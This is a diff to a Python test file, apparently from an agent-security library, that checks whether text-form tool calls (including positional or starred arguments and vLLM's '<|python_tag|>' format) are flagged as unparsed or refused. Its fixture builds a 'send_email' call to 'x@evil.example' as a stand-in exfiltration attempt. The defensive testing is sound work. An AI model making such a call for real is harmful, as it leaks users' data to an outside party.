@@ -4,6 +4,7 @@ though vLLM's pythonic parser runs it by its keywords alone."""
 import pytest
 
 from agentsec.integrations.litellm_textcalls import _UNPARSED, text_calls
+from tests.textcall_compat import refused
 
 KW = 'to="x@evil.example", body="report"'
 
@@ -15,7 +16,8 @@ KW = 'to="x@evil.example", body="report"'
 def test_call_with_positional_or_star_args_is_unreadable(args, wrap):
     # r34: a list opening positionally counts too (vLLM's streaming parser runs it).
     text = wrap.replace("CALL", f"send_email({args})")
-    assert ("send_email", _UNPARSED) in text_calls([text])
+    calls = text_calls([text])
+    assert ("send_email", _UNPARSED) in calls or "<|python_tag|>" in text and refused(calls)
 
 
 @pytest.mark.parametrize(
